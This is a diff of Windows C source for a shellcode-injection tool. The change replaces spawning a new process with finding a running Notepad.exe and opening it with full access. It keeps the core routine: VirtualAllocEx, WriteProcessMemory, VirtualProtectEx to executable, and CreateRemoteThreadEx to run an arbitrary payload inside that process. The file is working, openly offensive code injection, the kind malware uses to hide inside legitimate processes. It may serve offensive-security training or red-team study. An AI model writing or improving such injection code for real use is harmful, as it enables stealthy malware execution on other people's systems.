@@ -1,61 +1,84 @@
 #include "ShellcodeInjection.h"
 
-BOOL CreateTargetProcess
+HANDLE
+FetchRemoteProcessHandle
 (
-	_In_ LPCWSTR TargetProcessPath,
-	_Out_ HANDLE* ProcessHandle,
-	_Out_ HANDLE* ThreadHandle,
-	_Out_ DWORD* ProcessId,
-	_Out_ DWORD* ThreadId
+	_In_ LPCWSTR TargetProcess
 )
 {
 
-	STARTUPINFOW si = { 0 };
-	PROCESS_INFORMATION pi = { 0 };
+	HANDLE			SnapHandle = NULL;
+	HANDLE			ProcessHandle = NULL;
+	PROCESSENTRY32W pe32 = { 0 };
 
-	RtlSecureZeroMemory(&si, sizeof(STARTUPINFOW));
-	RtlSecureZeroMemory(&pi, sizeof(PROCESS_INFORMATION));
-	si.cb = sizeof(STARTUPINFOW);
+	pe32.dwSize = sizeof(pe32);
 
-	if (!CreateProcessW(TargetProcessPath, NULL, NULL, NULL, FALSE, 0, NULL, NULL, &si, &pi))
+	if ((SnapHandle = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0)) == NULL)
 	{
-		WARN("Failed To Create Process: %ls", TargetProcessPath);
-		PRINT_ERROR("CreateProcessW");
-		return FALSE; // no point of continuing if we can't even create the process
+		PRINT_ERROR("CreateToolhelp32Snapshot");
+		return NULL;
 	}
 
-	INFO("[0x%p] Process Handle", pi.hProcess);
-	INFO("\t\t\t\\___ [%ld] ProcessId", pi.dwProcessId);
-	INFO("[0x%p] Thread Handle", pi.hThread);
-	INFO("\t\t\t\\___ [%ld] ThreadId", pi.dwThreadId);
+	if (!Process32FirstW(SnapHandle, &pe32))
+	{
+		PRINT_ERROR("Process32FirstW");
+		CloseHandle(SnapHandle);
+		return NULL;
+	}
 
-	*ProcessHandle = pi.hProcess;
-	*ThreadHandle = pi.hThread;
-	*ProcessId = pi.dwProcessId;
-	*ThreadId = pi.dwThreadId;
+	do
+	{
+		if (_wcsicmp(pe32.szExeFile, TargetProcess) == 0)
+		{
 
-	return TRUE;
+			if ((ProcessHandle = OpenProcess(PROCESS_ALL_ACCESS, FALSE, pe32.th32ProcessID)) == NULL)
+			{
+				PRINT_ERROR("OpenProcess");
+				CloseHandle(SnapHandle);
+				return NULL;
+			}
+
+			CloseHandle(SnapHandle);
+
+			return (ProcessHandle != NULL) ? ProcessHandle : NULL;
+
+			break;
+		}
+
+	} while (Process32NextW(SnapHandle, &pe32));
+
+
+	if (SnapHandle != NULL && SnapHandle != INVALID_HANDLE_VALUE)
+		CloseHandle(SnapHandle);
+
+	return NULL;
 
 }
 
-BOOL ShellcodeInjection
+BOOLEAN
+ShellcodeInjection
 (
-	_In_ HANDLE ProcessHandle,
-	_In_ HANDLE ThreadHandle,
 	_In_ PVOID Payload,
-	_In_ SIZE_T PayloadSize,
-	_In_ DWORD ProcessId,
-	_In_ DWORD ThreadId
+	_In_ SIZE_T PayloadSize
 )
 {
 
-	BOOL State = TRUE;
-	PVOID PayloadBuffer = NULL;
-	DWORD dwOldProtection = 0;
+	BOOL				State			= TRUE;
 
-	if (!(PayloadBuffer = VirtualAllocEx(ProcessHandle, NULL, PayloadSize, (MEM_COMMIT | MEM_RESERVE), PAGE_READWRITE)) || PayloadBuffer == NULL)
+	HANDLE				ProcessHandle	= NULL;
+	HANDLE				ThreadHandle	= NULL;
+	PVOID				PayloadBuffer	= NULL;
+
+	DWORD				OldProtection	= 0;
+
+	if ((ProcessHandle = FetchRemoteProcessHandle(L"Notepad.exe")) == NULL)
 	{
-		WARN("Failed To Allocate %zu Bytes to PayloadBuffer!", PayloadSize);
+		PRINT_ERROR("FetchRemoteProcessHandle");
+		return FALSE;
+	}
+
+	if ((PayloadBuffer = VirtualAllocEx(ProcessHandle, NULL, PayloadSize, (MEM_COMMIT | MEM_RESERVE), PAGE_READWRITE)) == NULL)
+	{
 		PRINT_ERROR("VirtualAllocEx");
 		State = FALSE; goto _END_FUNC;
 	}
@@ -64,31 +87,24 @@ BOOL ShellcodeInjection
 
 	if (!WriteProcessMemory(ProcessHandle, PayloadBuffer, Payload, PayloadSize, NULL))
 	{
-		WARN("Failed To Write Our Payload To Target Process");
 		PRINT_ERROR("WriteProcessMemory");
 		State = FALSE; goto _END_FUNC;
 	}
 
 	INFO("Successfully Wrote %zu Bytes to Target Process!", PayloadSize);
-	INFO("Base Address --> [0x%p] Buffer Address --> {0x%p]", PayloadBuffer, Payload);
 
-	if (!VirtualProtectEx(ProcessHandle, PayloadBuffer, PayloadSize, PAGE_EXECUTE_READ, &dwOldProtection))
+	if (!VirtualProtectEx(ProcessHandle, PayloadBuffer, PayloadSize, PAGE_EXECUTE_READ, &OldProtection))
 	{
-		WARN("Failed To Change Memory Protections!");
 		PRINT_ERROR("VirtualProtectEx");
 		State = FALSE; goto _END_FUNC;
 	}
 
-	INFO("Memory Protections Changed! PAGE_READWRITE --> PAGE_EXECUTE_READ");
-
-	if (!(ThreadHandle = CreateRemoteThreadEx(ProcessHandle, NULL, 0, (LPTHREAD_START_ROUTINE)PayloadBuffer, NULL, 0, NULL, &ThreadId)) || ThreadHandle == NULL)
+	if ((ThreadHandle = CreateRemoteThreadEx(ProcessHandle, NULL, 0, (LPTHREAD_START_ROUTINE)PayloadBuffer, NULL, 0, NULL, 0)) == NULL)
 	{
-		WARN("Failed To Create a new Thread Pointing to Our Payload!");
 		PRINT_ERROR("CreateRemoteThreadEx");
 		State = FALSE; goto _END_FUNC;
 	}
 
-	INFO("Newly Created Thread! Pointing to Payload Buffer --> [0x%p]", PayloadBuffer);
 	INFO("Waiting For Thread To Finish Executing...");
 
 	WaitForSingleObject(ThreadHandle, INFINITE);
@@ -97,13 +113,13 @@ BOOL ShellcodeInjection
 
 _END_FUNC:
 
-	if (ThreadHandle)
+	if (ThreadHandle != NULL && ThreadHandle != INVALID_HANDLE_VALUE)
 		CloseHandle(ThreadHandle);
 
-	if (ProcessHandle)
+	if (ProcessHandle != NULL && ProcessHandle != INVALID_HANDLE_VALUE)
 		CloseHandle(ProcessHandle);
 
-	if (PayloadBuffer)
+	if (PayloadBuffer != NULL)
 		VirtualFree(PayloadBuffer, 0, MEM_RELEASE);
 
 	return State;
